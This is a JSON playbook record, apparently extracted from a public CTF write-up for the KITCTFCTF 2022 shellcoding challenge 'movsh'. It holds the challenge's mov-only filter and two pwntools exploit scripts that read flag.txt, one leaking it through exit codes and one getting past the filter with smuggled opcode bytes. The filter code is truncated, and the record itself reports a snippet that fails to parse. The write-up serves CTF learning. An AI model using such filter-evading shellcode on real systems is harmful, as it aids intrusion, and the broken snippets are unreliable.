@@ -1,0 +1,301 @@
+{
+  "id": "nobodyisnobody-write-ups-ee7dd35424b7",
+  "technique_id": "TECH-8EB6F3A157B37A63",
+  "name": "movsh",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "shellcode",
+  "platform": "KITCTFCTF.2022",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "docker"
+  ],
+  "technologies": [
+    "Python",
+    "Docker"
+  ],
+  "description": "movsh was a shellcoding challenge from KITCTFCTF 2022 the shellcode was read with a python script, this script was launched with socat listening on port 1338 here it is:* so this script check the passed hexadecimal shellcode for its size, then it disassemble it with capstone, and verify that every instructions of shellcode is a mov or a syscall and limit the number of syscall to 2, which is not enough for an open, read, write syscall to dump the flag.. and yes..a seccomp is in place too in the shellcode executor binary, that only allows open, read , write , exit syscalls... last but not least, we can see that the script will add this little piece of exit code to our shellcode: shellcode += b",
+  "concept": "movsh was a shellcoding challenge from KITCTFCTF 2022 the shellcode was read with a python script, this script was launched with socat listening on port 1338 here it is:* so this script check the passed hexadecimal shellcode for its size, then it disassemble it with capstone, and verify that every instructions of shellcode is a mov or a syscall and limit the number of syscall to 2, which is not enough for an open, read, write syscall to dump the flag.. and yes..a seccomp is in place too in the shellcode executor binary, that only allows open, read , write , exit syscalls... last but not least, we can see that the script will add this little piece of exit code to our shellcode: shellcode += b",
+  "objective": "Reproduce the documented solution for movsh and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "movsh",
+    "intended way",
+    "intended way (command 2)",
+    "unintended way"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "nobodyisnobody/write-ups",
+    "url": "https://github.com/nobodyisnobody/write-ups/blob/b9cec85168dd73a9e9329b44420024c64f48b8c1/KITCTFCTF.2022/pwn/movsh/README.md",
+    "author": "nobodyisnobody",
+    "license": "not stated",
+    "path": "KITCTFCTF.2022/pwn/movsh/README.md",
+    "commit": "b9cec85168dd73a9e9329b44420024c64f48b8c1",
+    "retrieved_at": "2026-11-26T14:00:32.065738+00:00",
+    "content_sha256": "34043641c9d09320994d558655fa73dcfbbc3adc13d66bc8daf5d804da2bfd62",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "24810f468681c2f9c83bbf060c33e06ff9c7fbd519f97ab58efd273aa339ebbb",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 5,
+      "passed": 4,
+      "failed": 1,
+      "skipped": 0,
+      "failures": [
+        {
+          "step": 1,
+          "kind": "python",
+          "error": "python: SyntaxError: unterminated string literal (detected at line 23) (<step-1>, line 23)"
+        }
+      ]
+    },
+    "extractor_version": "3",
+    "format": "markdown",
+    "source_urls": [
+      "https://github.com/nobodyisnobody/write-ups/blob/b9cec85168dd73a9e9329b44420024c64f48b8c1/KITCTFCTF.2022/pwn/movsh/README.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/nobodyisnobody/write-ups/blob/b9cec85168dd73a9e9329b44420024c64f48b8c1/KITCTFCTF.2022/pwn/movsh/README.md"
+  ],
+  "source_repository": "nobodyisnobody/write-ups",
+  "author": "nobodyisnobody",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 4/5 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T14:00:32.065773+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "movsh",
+      "shellcode",
+      "KITCTFCTF.2022"
+    ],
+    "services": [
+      "docker"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "movsh",
+      "phase": "analysis",
+      "title": "movsh",
+      "action": "movsh was a shellcoding challenge from KITCTFCTF 2022 the shellcode was read with a python script, this script was launched with socat listening on port 1338 here it is:* so this script check the passed hexadecimal shellcode for its size, then it disassemble it with capstone, and verify that every instructions of shellcode is a mov or a syscall and limit the number of syscall to 2, which is not enough for an open, read, write syscall to dump the flag.. and yes..a seccomp is in place too in the s",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from capstone import *\nimport subprocess\nimport tempfile\nimport signal\n\nMAX_SHELLCODE_LEN = 250\n\nmd = Cs(CS_ARCH_X86, CS_MODE_64)\n\ndef handler(signum, frame):\n    raise OSError(\"Wakeup\")\n\ndef verify_shellcode(shellcode):\n    # bypassing this filter is not intended\n    # however if you come up with a bypass feel free to use it\n    syscall_count = 0\n    for i in md.disasm(shellcode, 0x0):\n        if i.mnemonic != \"mov\" and i.mnemonic != \"syscall\":\n            print(\"Invalid instruction: \")\n            print(f\"{hex(i.address)}:\\t{i.mnemonic}\\t{i.op_str}\")\n            exit(0)\n        elif i.mnemonic == \"syscall\":\n            if syscall_count  \")[:MAX_SHELLCODE_LEN].strip().encode().lower()\n    \n    try:\n        shellcode_hex = bytes(list(filter(lambda c: chr(c) in \"0123456789abcdef\", shellcode_hex)))\n        shellcode = bytes.fromhex(shellcode_hex.decode())\n        verify_shellcode(shellcode)\n\n        # exit properly\n        shellcode += b\"\\xb8\\x3c\\x00\\x00\\x00\\x0f\\x05\"  # mov eax, 0x3c; syscall;\n        execute(shellcode)\n    except:\n        print(\"Invalid input\")\n\nif __name__ == \"__main__\":\n    main()",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "intended way",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "intended-way",
+      "phase": "analysis",
+      "title": "intended way",
+      "action": "when doing experiments with the provided docker, we can see that the shellcode executor will return us the exit code, that is the rdi register when reaching exit that is the intended way to resolve this challenge, you open the flag.txtfile, read it in memory (on stack for example), then you put first char in rdi register, it will be leaked by exit code when exiting.. you restart with second chars, third, etc.. and like that you will leak the flag without write, as you can see: here is the exploi",
+      "purpose": "",
+      "precondition": "",
+      "command": "Command './shellcode_executor /tmp/tmpfkdhv465' returned non-zero exit status 139.",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "return us the exit code, that is the rdi register when reaching exit that is the intended way to resolve this challenge, you open the flag.",
+      "next_step": "unintended way",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "intended-way-command-2",
+      "phase": "analysis",
+      "title": "intended way (command 2)",
+      "action": "when doing experiments with the provided docker, we can see that the shellcode executor will return us the exit code, that is the rdi register when reaching exit that is the intended way to resolve this challenge, you open the flag.txtfile, read it in memory (on stack for example), then you put first char in rdi register, it will be leaked by exit code when exiting.. you restart with second chars, third, etc.. and like that you will leak the flag without write, as you can see: here is the exploi",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#!/usr/bin/env python\n# -*- coding: utf-8 -*-\nfrom pwn import *\n\ncontext.update(arch=\"amd64\", os=\"linux\")\ncontext.log_level = 'error'\n\n# shortcuts\ndef sla(delim,line): return p.sendlineafter(delim,line)\ndef rcu(d1, d2=0):\n  p.recvuntil(d1, drop=True)\n  # return data between d1 and d2\n  if (d2):\n    return p.recvuntil(d2,drop=True)\n\nhost, port = \"kitctf.me\", \"1338\"\n\nflag = ''\n\nfor i in range(46):\n  p = remote(host,port)\n  shellc = asm('''\n  // open\n  mov eax,0\n  mov ecx, 0x67616C66\n  mov [rsp],ecx\n  mov ecx, 0x7478742E\n  mov [rsp+4],ecx\n  mov [rsp+8],eax\n  mov rdi,rsp\n  mov rsi,rax\n  mov al,2\n  syscall\n\n  // read\n  mov rdi,rax\n  mov rsi,rsp\n  mov edx,0x200\n  mov eax,0\n  syscall\n\n  mov rdi,[rsi+%d]\t/* leak flag byte with exit code */\n  ''' % i)\n  sla('> ', binascii.hexlify(shellc))\n  flag += chr(int(rcu('exit status ', '.'),10))\n  print(flag)\n  p.close()",
+      "language": "python",
+      "tool": "",
+      "expected": "return us the exit code, that is the rdi register when reaching exit that is the intended way to resolve this challenge, you open the flag.",
+      "next_step": "unintended way",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "unintended-way",
+      "phase": "analysis",
+      "title": "unintended way",
+      "action": "There is also an unintended way to resolve this challenge. if we use a shellcode like this: the last bytes 0xc6, 0x86 will change the mov eax,0x3c instruction that is added at the end of our shellcode, to a mov byte ptr[rsi+0x3cb8],0x00 instruction it will \"erased\" the mov eax, 0x3c instruction next, that will be included with our opcodes.. and it will permit us to use the last syscall (the exit one added), to call write and dump the flag in only one shot.. it looks like this trick bypass the ca\n\nDocumented artifact:\n// open 'flag.txt'\n  mov eax,0\n  mov ecx, 0x67616C66\n  mov [rsp],ecx\n  mov ecx, 0x7478742E\n  mov [rsp+4],ecx\n  mov [rsp+8],rax\n  mov rdi,rsp\n  mov rsi,rax\n  mov al,2\n  syscall\n  // read flag onto stack\n  mov rdi,rax\n  mov rdx,rsp\n  mov dx,0\n  mov rsi,rdx\n  mov edx,0x200\n  mov eax,0\n  syscall\n  mov rdx,rax\n\n  mov eax,1\n  mov edi,0\n  .byte 0xc6,0x86",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "assembly",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "unintended-way-command-2",
+      "phase": "analysis",
+      "title": "unintended way (command 2)",
+      "action": "There is also an unintended way to resolve this challenge. if we use a shellcode like this: the last bytes 0xc6, 0x86 will change the mov eax,0x3c instruction that is added at the end of our shellcode, to a mov byte ptr[rsi+0x3cb8],0x00 instruction it will \"erased\" the mov eax, 0x3c instruction next, that will be included with our opcodes.. and it will permit us to use the last syscall (the exit one added), to call write and dump the flag in only one shot.. it looks like this trick bypass the ca",
+      "purpose": "",
+      "precondition": "",
+      "command": "pwn asm -c amd64 'mov byte ptr[rsi+0x3cb8],0x00'\nc686b83c000000",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "unintended-way-command-3",
+      "phase": "analysis",
+      "title": "unintended way (command 3)",
+      "action": "There is also an unintended way to resolve this challenge. if we use a shellcode like this: the last bytes 0xc6, 0x86 will change the mov eax,0x3c instruction that is added at the end of our shellcode, to a mov byte ptr[rsi+0x3cb8],0x00 instruction it will \"erased\" the mov eax, 0x3c instruction next, that will be included with our opcodes.. and it will permit us to use the last syscall (the exit one added), to call write and dump the flag in only one shot.. it looks like this trick bypass the ca",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#!/usr/bin/env python\n# -*- coding: utf-8 -*-\nfrom pwn import *\n\ncontext.update(arch=\"amd64\", os=\"linux\")\ncontext.log_level = 'info'\n\n# shortcuts\ndef sla(delim,line): return p.sendlineafter(delim,line)\ndef rcu(d1, d2=0):\n  p.recvuntil(d1, drop=True)\n  # return data between d1 and d2\n  if (d2):\n    return p.recvuntil(d2,drop=True)\n\nhost, port = \"kitctf.me\", \"1338\"\n\nshellc = asm('''\n  mov eax,0\n  mov ecx, 0x67616C66\n  mov [rsp],ecx\n  mov ecx, 0x7478742E\n  mov [rsp+4],ecx\n  mov [rsp+8],rax\n  mov rdi,rsp\n  mov rsi,rax\n  mov al,2\n  syscall\n\n  mov rdi,rax\n  mov rdx,rsp\n  mov dx,0\n  mov rsi,rdx\n  mov edx,0x200\n  mov eax,0\n  syscall\n  mov rdx,rax\n\n  mov eax,1\n  mov edi,0\n  .byte 0xc6,0x86\n''')\n\nif args.DOCKER:\n  p = remote('127.0.0.1',1338)\nelse:\n  p = remote(host,port)\n\n# send shellcode encoded in hex\nsla('> ', binascii.hexlify(shellc))\n\np.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "movsh",
+      "phase": "analysis",
+      "title": "movsh",
+      "action": "movsh was a shellcoding challenge from KITCTFCTF 2022 the shellcode was read with a python script, this script was launched with socat listening on port 1338 here it is:* so this script check the passed hexadecimal shellcode for its size, then it disassemble it with capstone, and verify that every instructions of shellcode is a mov or a syscall and limit the number of syscall to 2, which is not enough for an open, read, write syscall to dump the flag.. and yes..a seccomp is in place too in the s",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from capstone import *\nimport subprocess\nimport tempfile\nimport signal\n\nMAX_SHELLCODE_LEN = 250\n\nmd = Cs(CS_ARCH_X86, CS_MODE_64)\n\ndef handler(signum, frame):\n    raise OSError(\"Wakeup\")\n\ndef verify_shellcode(shellcode):\n    # bypassing this filter is not intended\n    # however if you come up with a bypass feel free to use it\n    syscall_count = 0\n    for i in md.disasm(shellcode, 0x0):\n        if i.mnemonic != \"mov\" and i.mnemonic != \"syscall\":\n            print(\"Invalid instruction: \")\n            print(f\"{hex(i.address)}:\\t{i.mnemonic}\\t{i.op_str}\")\n            exit(0)\n        elif i.mnemonic == \"syscall\":\n            if syscall_count  \")[:MAX_SHELLCODE_LEN].strip().encode().lower()\n    \n    try:\n        shellcode_hex = bytes(list(filter(lambda c: chr(c) in \"0123456789abcdef\", shellcode_hex)))\n        shellcode = bytes.fromhex(shellcode_hex.decode())\n        verify_shellcode(shellcode)\n\n        # exit properly\n        shellcode += b\"\\xb8\\x3c\\x00\\x00\\x00\\x0f\\x05\"  # mov eax, 0x3c; syscall;\n        execute(shellcode)\n    except:\n        print(\"Invalid input\")\n\nif __name__ == \"__main__\":\n    main()",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "intended way",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "intended-way",
+      "phase": "analysis",
+      "title": "intended way",
+      "action": "when doing experiments with the provided docker, we can see that the shellcode executor will return us the exit code, that is the rdi register when reaching exit that is the intended way to resolve this challenge, you open the flag.txtfile, read it in memory (on stack for example), then you put first char in rdi register, it will be leaked by exit code when exiting.. you restart with second chars, third, etc.. and like that you will leak the flag without write, as you can see: here is the exploi",
+      "purpose": "",
+      "precondition": "",
+      "command": "Command './shellcode_executor /tmp/tmpfkdhv465' returned non-zero exit status 139.",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "return us the exit code, that is the rdi register when reaching exit that is the intended way to resolve this challenge, you open the flag.",
+      "next_step": "unintended way",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "intended-way-command-2",
+      "phase": "analysis",
+      "title": "intended way (command 2)",
+      "action": "when doing experiments with the provided docker, we can see that the shellcode executor will return us the exit code, that is the rdi register when reaching exit that is the intended way to resolve this challenge, you open the flag.txtfile, read it in memory (on stack for example), then you put first char in rdi register, it will be leaked by exit code when exiting.. you restart with second chars, third, etc.. and like that you will leak the flag without write, as you can see: here is the exploi",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#!/usr/bin/env python\n# -*- coding: utf-8 -*-\nfrom pwn import *\n\ncontext.update(arch=\"amd64\", os=\"linux\")\ncontext.log_level = 'error'\n\n# shortcuts\ndef sla(delim,line): return p.sendlineafter(delim,line)\ndef rcu(d1, d2=0):\n  p.recvuntil(d1, drop=True)\n  # return data between d1 and d2\n  if (d2):\n    return p.recvuntil(d2,drop=True)\n\nhost, port = \"kitctf.me\", \"1338\"\n\nflag = ''\n\nfor i in range(46):\n  p = remote(host,port)\n  shellc = asm('''\n  // open\n  mov eax,0\n  mov ecx, 0x67616C66\n  mov [rsp],ecx\n  mov ecx, 0x7478742E\n  mov [rsp+4],ecx\n  mov [rsp+8],eax\n  mov rdi,rsp\n  mov rsi,rax\n  mov al,2\n  syscall\n\n  // read\n  mov rdi,rax\n  mov rsi,rsp\n  mov edx,0x200\n  mov eax,0\n  syscall\n\n  mov rdi,[rsi+%d]\t/* leak flag byte with exit code */\n  ''' % i)\n  sla('> ', binascii.hexlify(shellc))\n  flag += chr(int(rcu('exit status ', '.'),10))\n  print(flag)\n  p.close()",
+      "language": "python",
+      "tool": "",
+      "expected": "return us the exit code, that is the rdi register when reaching exit that is the intended way to resolve this challenge, you open the flag.",
+      "next_step": "unintended way",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "unintended-way",
+      "phase": "analysis",
+      "title": "unintended way",
+      "action": "There is also an unintended way to resolve this challenge. if we use a shellcode like this: the last bytes 0xc6, 0x86 will change the mov eax,0x3c instruction that is added at the end of our shellcode, to a mov byte ptr[rsi+0x3cb8],0x00 instruction it will \"erased\" the mov eax, 0x3c instruction next, that will be included with our opcodes.. and it will permit us to use the last syscall (the exit one added), to call write and dump the flag in only one shot.. it looks like this trick bypass the ca\n\nDocumented artifact:\n// open 'flag.txt'\n  mov eax,0\n  mov ecx, 0x67616C66\n  mov [rsp],ecx\n  mov ecx, 0x7478742E\n  mov [rsp+4],ecx\n  mov [rsp+8],rax\n  mov rdi,rsp\n  mov rsi,rax\n  mov al,2\n  syscall\n  // read flag onto stack\n  mov rdi,rax\n  mov rdx,rsp\n  mov dx,0\n  mov rsi,rdx\n  mov edx,0x200\n  mov eax,0\n  syscall\n  mov rdx,rax\n\n  mov eax,1\n  mov edi,0\n  .byte 0xc6,0x86",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "assembly",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "unintended-way-command-2",
+      "phase": "analysis",
+      "title": "unintended way (command 2)",
+      "action": "There is also an unintended way to resolve this challenge. if we use a shellcode like this: the last bytes 0xc6, 0x86 will change the mov eax,0x3c instruction that is added at the end of our shellcode, to a mov byte ptr[rsi+0x3cb8],0x00 instruction it will \"erased\" the mov eax, 0x3c instruction next, that will be included with our opcodes.. and it will permit us to use the last syscall (the exit one added), to call write and dump the flag in only one shot.. it looks like this trick bypass the ca",
+      "purpose": "",
+      "precondition": "",
+      "command": "pwn asm -c amd64 'mov byte ptr[rsi+0x3cb8],0x00'\nc686b83c000000",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "unintended-way-command-3",
+      "phase": "analysis",
+      "title": "unintended way (command 3)",
+      "action": "There is also an unintended way to resolve this challenge. if we use a shellcode like this: the last bytes 0xc6, 0x86 will change the mov eax,0x3c instruction that is added at the end of our shellcode, to a mov byte ptr[rsi+0x3cb8],0x00 instruction it will \"erased\" the mov eax, 0x3c instruction next, that will be included with our opcodes.. and it will permit us to use the last syscall (the exit one added), to call write and dump the flag in only one shot.. it looks like this trick bypass the ca",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#!/usr/bin/env python\n# -*- coding: utf-8 -*-\nfrom pwn import *\n\ncontext.update(arch=\"amd64\", os=\"linux\")\ncontext.log_level = 'info'\n\n# shortcuts\ndef sla(delim,line): return p.sendlineafter(delim,line)\ndef rcu(d1, d2=0):\n  p.recvuntil(d1, drop=True)\n  # return data between d1 and d2\n  if (d2):\n    return p.recvuntil(d2,drop=True)\n\nhost, port = \"kitctf.me\", \"1338\"\n\nshellc = asm('''\n  mov eax,0\n  mov ecx, 0x67616C66\n  mov [rsp],ecx\n  mov ecx, 0x7478742E\n  mov [rsp+4],ecx\n  mov [rsp+8],rax\n  mov rdi,rsp\n  mov rsi,rax\n  mov al,2\n  syscall\n\n  mov rdi,rax\n  mov rdx,rsp\n  mov dx,0\n  mov rsi,rdx\n  mov edx,0x200\n  mov eax,0\n  syscall\n  mov rdx,rax\n\n  mov eax,1\n  mov edi,0\n  .byte 0xc6,0x86\n''')\n\nif args.DOCKER:\n  p = remote('127.0.0.1',1338)\nelse:\n  p = remote(host,port)\n\n# send shellcode encoded in hex\nsla('> ', binascii.hexlify(shellc))\n\np.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "socat",
+    "python",
+    "pwntools",
+    "file",
+    "docker"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T14:00:32.496522+00:00",
+  "updated_at": "2026-11-26T14:00:32.496539+00:00"
+}
